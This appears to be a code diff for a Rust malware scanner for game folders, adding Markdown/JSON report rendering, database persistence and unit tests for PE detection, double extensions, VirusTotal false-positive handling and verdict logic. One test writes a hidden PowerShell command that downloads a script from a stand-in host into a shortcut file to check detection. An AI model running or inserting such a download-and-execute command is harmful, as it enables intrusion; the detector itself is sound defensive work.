+        for det in &d.detections { m.push_str(&format!("- Detecção: {det}\n")); }
+        m.push('\n');
+    }
+    if let Some(dep) = &r.dependencies {
+        m.push_str("## Dependências, ativação e comportamento\n\n");
+        m.push_str(&format!("- Executáveis/DLLs analisados: {} | erros de parse: {}\n- Imports: {} de sistema, {} locais, {} ausentes\n- Arquivos de script/ativação analisados: {}\n",
+            dep.scanned_pe, dep.parse_errors, dep.imports_summary.system, dep.imports_summary.local, dep.imports_summary.absent, dep.script_files_scanned));
+        if !dep.indicators.urls.is_empty() {
+            m.push_str("\n### URLs encontradas\n\n");
+            for u in dep.indicators.urls.iter().take(80) { m.push_str(&format!("- {u}\n")); }
+        }
+        if !dep.indicators.ips.is_empty() {
+            m.push_str("\n### IPs encontrados\n\n");
+            for ip in dep.indicators.ips.iter().take(80) { m.push_str(&format!("- {ip}\n")); }
+        }
+        m.push_str("\n### Achados de dependências/ativação\n\n");
+        if dep.findings.is_empty() { m.push_str("Nenhum achado.\n"); }
+        for f in &dep.findings {
+            m.push_str(&format!("- **[{}] {}** — {}\n  - `{}`\n", f.severity.label(), f.title, f.detail, f.path.clone().unwrap_or_default()));
+        }
+        if !dep.executables.is_empty() {
+            m.push_str("\n### Imports por executável\n\n");
+            for exe in dep.executables.iter().take(120) {
+                let absent: Vec<&str> = exe.imports.iter().filter(|i| i.kind == "ausente").map(|i| i.name.as_str()).collect();
+                m.push_str(&format!("- `{}` ({}, {} imports{})\n", exe.rel_path, exe.arch,
+                    exe.imports.len(), if absent.is_empty() { String::new() } else { format!("; ausentes: {}", absent.join(", ")) }));
+            }
+        }
+        m.push('\n');
+    }
+    if let Some(net) = &r.network {
+        m.push_str("## Rede em execução\n\n");
+        m.push_str(&format!("- Modo: {} | duração: {} s | conexões observadas: {} | suspeitas: {}\n", net.mode, net.duration_secs, net.events.len(), net.suspicious_count));
+        for e in &net.events {
+            m.push_str(&format!("- {} (PID {}, {}) → {}:{} {}{}\n", e.process, e.pid, e.protocol, e.remote_ip, e.remote_port, e.hostname.clone().unwrap_or_default(),
+                if e.suspicious { format!(" — SUSPEITO: {}", e.reasons.join("; ")) } else { String::new() }));
+        }
+        for n in &net.notes { m.push_str(&format!("- Nota: {n}\n")); }
+        m.push('\n');
+    }
+    if !r.notes.is_empty() {
+        m.push_str("## Observações\n\n");
+        for n in &r.notes { m.push_str(&format!("- {n}\n")); }
+    }
+    m
+}
+
+/// Grava JSON + Markdown em `reports_dir` (ou pasta informada).
+pub fn write_report_files(report: &ScanReport, reports_dir: &Path) -> Result<(PathBuf, PathBuf), String> {
+    std::fs::create_dir_all(reports_dir).map_err(|e| e.to_string())?;
+    let json_path = reports_dir.join(format!("{}.json", report.id));
+    let md_path = reports_dir.join(format!("{}.md", report.id));
+    std::fs::write(&json_path, serde_json::to_string_pretty(report).map_err(|e| e.to_string())?).map_err(|e| e.to_string())?;
+    std::fs::write(&md_path, render_markdown(report)).map_err(|e| e.to_string())?;
+    Ok((json_path, md_path))
+}
+
+/// Persiste o scan no banco + arquivos de relatorio.
+pub fn persist_report(report: &ScanReport, db_path: &Path, reports_dir: &Path) -> Result<(PathBuf, PathBuf), String> {
+    let paths = write_report_files(report, reports_dir)?;
+    let row = ScanSummaryRow {
+        id: report.id.clone(), target_name: report.target_name.clone(), target_path: report.target_path.clone(),
+        kind: report.kind.clone(), started_at: report.started_at.clone(), finished_at: report.finished_at.clone(),
+        verdict: report.verdict.label().to_string(), summary: report.verdict_reason.clone(),
+    };
+    let json = serde_json::to_string(report).map_err(|e| e.to_string())?;
+    save_scan_row(db_path, &row, &json)?;
+    Ok(paths)
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn tmp(tag: &str) -> PathBuf {
+        let p = std::env::temp_dir().join(format!("pcs-scan-{}-{tag}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&p);
+        std::fs::create_dir_all(&p).unwrap();
+        p
+    }
+
+    fn fake_pe() -> Vec<u8> {
+        let mut b = vec![0u8; 0x80];
+        b[0] = b'M'; b[1] = b'Z';
+        b[0x3c..0x40].copy_from_slice(&0x40u32.to_le_bytes());
+        b[0x40..0x44].copy_from_slice(b"PE\0\0");
+        b
+    }
+
+    #[test]
+    fn pe_detection_and_double_extension() {
+        let root = tmp("pe");
+        let exe = root.join("real.exe");
+        std::fs::write(&exe, fake_pe()).unwrap();
+        let txt = root.join("nao.txt");
+        std::fs::write(&txt, b"apenas texto").unwrap();
+        assert!(is_pe_file(&exe));
+        assert!(!is_pe_file(&txt));
+        assert!(is_pe_bytes(&fake_pe()));
+        assert!(has_double_extension("foto.jpg.exe"));
+        assert!(has_double_extension("documento.pdf.scr"));
+        assert!(!has_double_extension("jogo.exe"));
+        assert!(!has_double_extension("arquivo.tar.gz"));
+        assert!(!has_double_extension("v1.2.exe"));
+        let _ = std::fs::remove_dir_all(&root);
+    }
+
+    #[test]
+    fn inventory_hashes_and_flags_hidden_pe() {
+        let root = tmp("inv");
+        std::fs::write(root.join("a.exe"), fake_pe()).unwrap();
+        std::fs::write(root.join("foto.png"), fake_pe()).unwrap();
+        std::fs::write(root.join("leia.txt"), b"abc").unwrap();
+        let entries = collect_inventory(&root, &ScanOptions { skip_authenticode: true, ..Default::default() }, None, &mut |_, _, _| {}).unwrap();
+        assert_eq!(entries.len(), 3);
+        let abc = entries.iter().find(|e| e.rel == "leia.txt").unwrap();
+        assert_eq!(abc.sha256, "ba7816bf8f01cfea414140de5dae2223b00361a396177a9cb410ff61f20015ad");
+        assert!(entries.iter().find(|e| e.rel == "foto.png").unwrap().is_pe);
+        let findings = heuristic_findings(&entries);
+        assert!(findings.iter().any(|f| f.rule == "pe_hidden_ext" && f.severity == Severity::High));
+        let _ = std::fs::remove_dir_all(&root);
+    }
+
+    #[test]
+    fn lnk_suspicious_detects_powershell_and_url() {
+        let root = tmp("lnk");
+        let bad = root.join("atalho.lnk");
+        let mut bytes: Vec<u8> = Vec::new();
+        for ch in "powershell.exe -w hidden -c iwr http://mau.example/x.ps1".encode_utf16() { bytes.extend_from_slice(&ch.to_le_bytes()); }
+        std::fs::write(&bad, &bytes).unwrap();
+        let (sev, detail) = lnk_suspicion(&bad).expect("deve detectar");
+        assert_eq!(sev, Severity::High);
+        assert!(detail.to_lowercase().contains("powershell"));
+        let ok = root.join("jogo.lnk");
+        let mut okb: Vec<u8> = Vec::new();
+        for ch in r"C:\Games\MeuJogo\jogo.exe".encode_utf16() { okb.extend_from_slice(&ch.to_le_bytes()); }
+        std::fs::write(&ok, okb).unwrap();
+        assert!(lnk_suspicion(&ok).is_none());
+        let _ = std::fs::remove_dir_all(&root);
+    }
+
+    #[test]
+    fn crack_fp_rule_turns_small_vt_hits_informative() {
+        let entry = FileEntry {
+            path: PathBuf::from(r"C:\Games\X\steam_api64.dll"), rel: r"X\steam_api64.dll".into(), size: 300000,
+            sha256: "a".repeat(64), is_pe: true, ext: "dll".into(), risk: true, hashed: true, signature: None,
+        };
+        let mut raw = json!({});
+        raw["x"] = json!(1);
+        let mut r = VTResult::from_stats(&entry.sha256, &json!({"malicious": 2, "suspicious": 0, "undetected": 65, "harmless": 2}), raw);
+        let f = vt_findings(&[entry.clone()], &[r.clone()]);
+        assert_eq!(f.len(), 1);
+        assert_eq!(f[0].severity, Severity::Info);
+        assert!(f[0].title.contains("falso positivo"));
+        // 4 engines ja nao e FP inocente
+        r.malicious = 4;
+        let f2 = vt_findings(&[entry], &[r]);
+        assert_eq!(f2[0].severity, Severity::High);
+    }
+
+    #[test]
+    fn verdict_logic_covers_threat_suspect_clean_inconclusive() {
+        let none: Vec<Finding> = vec![];
+        assert_eq!(compute_verdict(&none, true, true, false, 0, 0, 0, 0, 0).0, Verdict::Ameaca);
+        assert_eq!(compute_verdict(&none, false, false, true, 1, 1, 1, 0, 0).0, Verdict::Ameaca);
+        let high = vec![Finding::new("ativacao", Severity::High, "r", "t", "d", None)];
+        assert_eq!(compute_verdict(&high, true, false, false, 0, 0, 0, 0, 0).0, Verdict::Suspeito);
+        assert_eq!(compute_verdict(&none, true, false, false, 0, 0, 0, 0, 0).0, Verdict::Limpo);
+        assert_eq!(compute_verdict(&none, false, false, true, 0, 0, 0, 1, 0).0, Verdict::Suspeito);
+        assert_eq!(compute_verdict(&none, false, false, false, 0, 0, 0, 0, 0).0, Verdict::Inconclusivo);
+        assert_eq!(compute_verdict(&none, false, false, true, 10, 10, 0, 0, 5).0, Verdict::Inconclusivo);
+    }
+
+    #[test]
+    fn accepted_fp_by_hash_filters_findings() {
+        let f = Finding::new("x", Severity::High, "r", "t", "d", None).with_hash(&"b".repeat(64));
+        let mut keys = HashSet::new();
+        assert!(!apply_accepted(&[f.clone()], &keys)[0].accepted);
+        keys.insert("b".repeat(64));
+        let marked = apply_accepted(&[f], &keys);
+        assert!(marked[0].accepted);
+        assert!(effective_findings(&marked).is_empty());
+    }
+
+    #[test]
+    fn db_accept_fp_and_report_roundtrip() {
+        let root = tmp("db");
+        let db = root.join("scans.db");
+        let reports = root.join("reports");
+        accept_fp(&db, "ABC123", "FP de crack").unwrap();
+        assert_eq!(list_accepted_fps(&db).len(), 1);
+        remove_accepted_fp(&db, "abc123").unwrap();
+        assert!(list_accepted_fps(&db).is_empty());
+
+        let report = ScanReport {
+            id: "scan-teste".into(), target_name: "Jogo Teste".into(), target_path: r"C:\Games\Teste".into(), kind: "pasta".into(),
+            started_at: "2026-12-17T10:00:00-03:00".into(), finished_at: "2026-12-17T10:00:05-03:00".into(), duration_ms: 5000,
+            verdict: Verdict::Suspeito, verdict_reason: "achado alto".into(),
+            inventory: InventorySummary { total_files: 2, total_bytes: 2048, hashed_files: 2, pe_files: 1, risk_files: 1, vt_queue_files: 1, ..Default::default() },
+            findings: vec![Finding::new("teste", Severity::High, "r", "Achado teste", "detalhe", Some(Path::new(r"C:\Games\Teste\x.exe")))],
+            vt_results: vec![], vt_pending_quota: 0, vt_errors: vec![], vt_key_present: false,
+            defender: None, dependencies: None, network: None, notes: vec!["nota".into()],
+        };
+        let (json_p, md_p) = persist_report(&report, &db, &reports).unwrap();
+        assert!(json_p.exists() && md_p.exists());
+        let md = std::fs::read_to_string(&md_p).unwrap();
+        assert!(md.contains("Suspeito") && md.contains("Achado teste"));
+        let rows = list_scans(&db, 10);
+        assert_eq!(rows.len(), 1);
+        assert_eq!(latest_scan_for(&db, r"c:\games\teste").unwrap().id, "scan-teste");
+        let loaded: ScanReport = serde_json::from_str(&get_scan_report(&db, "scan-teste").unwrap()).unwrap();
+        assert_eq!(loaded.inventory.total_files, 2);
+        let _ = std::fs::remove_dir_all(&root);
+    }
+}
